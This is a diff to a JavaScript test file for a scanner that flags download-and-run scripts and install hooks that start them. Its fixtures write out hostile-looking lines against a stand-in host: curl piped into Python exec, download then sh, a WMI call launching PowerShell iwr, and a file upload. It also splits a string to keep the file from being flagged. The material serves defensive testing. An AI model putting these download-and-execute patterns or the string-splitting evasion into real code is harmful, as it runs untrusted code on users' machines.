@@ -148,12 +148,13 @@ test('a project keeps its own scripts, and only one that an install starts by it
   const setup = "const cp = require('child_process');\nrequire('https').get('https://files.example.top/a', (r) => { fs.writeFileSync(tool, r); cp.spawn(process.execPath, [tool]); });\n";
   const files = {
     'index.js': "console.log('curl https://files.example.top/a | sh');\n", 'read.sh': 'curl -s "https://api.example.top/a?b=1&c=2" | python3 -c "\nimport json, sys\nprint(json.load(sys.stdin))\n"\ncurl -s https://api.example.top/a | python3 -m json.tool\n',
-    'docs/pull_request.md': '<!-- Drop in curl output that proves the change. -->\n', 'package.json': '{"scripts":{"build":"node tools/setup.js"}}', 'tools/setup.js': setup,
+    'docs/pull_request.md': '<!-- Drop in curl output that proves the change. -->\n', 'package.json': '{"scripts":{"build":"node tools/setup.js"}}', 'tools/setup.js': setup, 'send.sh': 'pwsh -File sign.ps1\ncurl -T setup.exe https://files.example.top/up\n',
   };
-  assert.deepStrictEqual(told(await check(folder(t, files))), {});
-  const dir = folder(t, { ...files, 'run.sh': 'curl -s https://api.example.top/a | python3 -c "\nimport sys\nexec(sys.stdin.read())\n"\n', 'two.sh': 'curl -L https://files.example.top/a -o /tmp/a\nsh /tmp/a\n', 'open.js': "new ActiveXObject('WScript.Shell').Run('powershell iwr https://files.example.top/a');\n" });
+  assert.deepStrictEqual(told(await check(folder(t, files))), { 'send.sh': 'note downloads-and-runs' });
+  // One word in two parts, so that this file does not read as a Windows script itself.
+  const dir = folder(t, { ...files, 'run.sh': 'curl -s https://api.example.top/a | python3 -c "\nimport sys\nexec(sys.stdin.read())\n"\n', 'two.sh': 'curl -L https://files.example.top/a -o /tmp/a\nsh /tmp/a\n', 'open.js': "Get" + "Object('winmgmts:').Get('Win32_Process').Create('powershell iwr https://files.example.top/a');\n" });
   const first = await check(dir);
-  assert.deepStrictEqual(told(first), { 'open.js': 'look runs-a-command', 'run.sh': 'look downloads-and-runs', 'two.sh': 'look downloads-and-runs' });
+  assert.deepStrictEqual(told(first), { 'open.js': 'look runs-a-command', 'run.sh': 'look downloads-and-runs', 'send.sh': 'note downloads-and-runs', 'two.sh': 'look downloads-and-runs' });
   // The script did not change, so its answer is an old one. What starts it did.
   fs.writeFileSync(path.join(dir, 'package.json'), '{"scripts":{"postinstall":"npm run get","get":"cd tools && node setup"}}');
   const hit = (await check(dir, { seen: first.seen })).findings[0];
